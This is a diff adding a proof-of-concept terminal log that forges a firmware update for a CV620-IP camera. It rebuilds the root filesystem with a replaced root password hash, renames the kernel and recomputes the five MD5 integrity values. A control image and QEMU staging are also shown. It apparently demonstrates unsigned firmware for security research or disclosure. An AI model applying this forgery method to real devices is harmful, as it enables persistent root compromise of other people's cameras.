@@ -1,0 +1,37 @@
+$ sha256sum CV620-IP_CV620-NDI_Master_VHB124.bin          # vendor image, extracted from the vendor zip
+554d36531f1f055464de811d99c4eb19c79e21a8270be477518c23bd6d3b0120
+
+$ python3 -I poc/forge.py <vendor image> poc.squashfs poc.bin        # tampered image, all 5 MD5 values recomputed
+[*] vendor sections: off=0x78 size=0x18000, off=0x18078 size=0x25800, off=0x3D878 size=0x257800, off=0x295078 size=0x1660000
+[*] UBI volume id 0: 177 LEBs, type dynamic, used_ebs=0, data_pad=0, data_crc=0
+[*] new SquashFS: 22437888 bytes (capacity of the same 177 LEBs: 22474752)
+[*] kernel: uImage name b'Linux-2.6.37_DM8127_CV620IP_TL1' -> b'PoC-UNSIGNED-Linux-2.6.37_DM8127', HCRC=0x98385245 DCRC=0x144BF8F0
+    header     MD5  vendor 9de382926bae6fc097e04992fc299161  ->  forged 7d9d5132dd511ec96d54a42b3c400c46  
+    uboot-min  MD5  vendor ab5b083b92afd1e597082029cd4178c1  ->  forged ab5b083b92afd1e597082029cd4178c1  (unchanged)
+    uboot      MD5  vendor f9dd1d2b54e5f0093fd8918584203875  ->  forged f9dd1d2b54e5f0093fd8918584203875  (unchanged)
+    kernel     MD5  vendor 775706ced1f10dcf7bd1baefe4beb849  ->  forged e6c26a4fdb4e706e70a059d8b8787c8f  
+    filesystem MD5  vendor 9e7427bae0040d0a02638e93f353fd47  ->  forged d67648cb6b93a71d4fafa620745259eb  
+[+] wrote forge_poc.bin (26169464 bytes, sha256 adadb785b60a472833bb50b0502e224f9910f5fdf99deb9c1f16dbfdc8843704)
+
+$ python3 -I poc/forge.py <vendor image> poc.squashfs poc-nomd5.bin --no-md5   # control: same tampering, vendor MD5 values kept
+[*] vendor sections: off=0x78 size=0x18000, off=0x18078 size=0x25800, off=0x3D878 size=0x257800, off=0x295078 size=0x1660000
+[*] UBI volume id 0: 177 LEBs, type dynamic, used_ebs=0, data_pad=0, data_crc=0
+[*] new SquashFS: 22437888 bytes (capacity of the same 177 LEBs: 22474752)
+[*] kernel: uImage name b'Linux-2.6.37_DM8127_CV620IP_TL1' -> b'PoC-UNSIGNED-Linux-2.6.37_DM8127', HCRC=0x98385245 DCRC=0x144BF8F0
+[*] --no-md5: stale vendor digests kept (control image)
+    header     MD5  vendor 9de382926bae6fc097e04992fc299161  ->  forged 9de382926bae6fc097e04992fc299161  (unchanged)
+    uboot-min  MD5  vendor ab5b083b92afd1e597082029cd4178c1  ->  forged ab5b083b92afd1e597082029cd4178c1  (unchanged)
+    uboot      MD5  vendor f9dd1d2b54e5f0093fd8918584203875  ->  forged f9dd1d2b54e5f0093fd8918584203875  (unchanged)
+    kernel     MD5  vendor 775706ced1f10dcf7bd1baefe4beb849  ->  forged 775706ced1f10dcf7bd1baefe4beb849  (unchanged)
+    filesystem MD5  vendor 9e7427bae0040d0a02638e93f353fd47  ->  forged 9e7427bae0040d0a02638e93f353fd47  (unchanged)
+[+] wrote forge_poc-nomd5.bin (26169464 bytes, sha256 e7dcecfe5fedd6747df57b9c8afbcd78f63a6bae6da63bc54aeee97d7332429c)
+
+$ sha256sum   # rebuilt in this run  vs.  the files staged in the QEMU guest
+adadb785b60a4728  rebuilt:  forge_poc.bin
+e7dcecfe5fedd674  rebuilt:  forge_poc-nomd5.bin
+adadb785b60a4728  VM  guest: CV620-IP_CV620-NDI_Master_VHB124_poc.bin
+e7dcecfe5fedd674  VM  guest: CV620-IP_CV620-NDI_Master_VHB124_poc-nomd5.bin
+
+$ head -1 etc/passwd    # vendor rootfs  |  poc.squashfs = vendor rootfs rebuilt by rebuild_rootfs.sh (only this line differs)
+vendor     : root:cQYgz2BlsPmOU:0:0:root:/home/root:/bin/sh
+poc.squashfs: root:aauC/F6S2Us.k:0:0:root:/home/root:/bin/sh
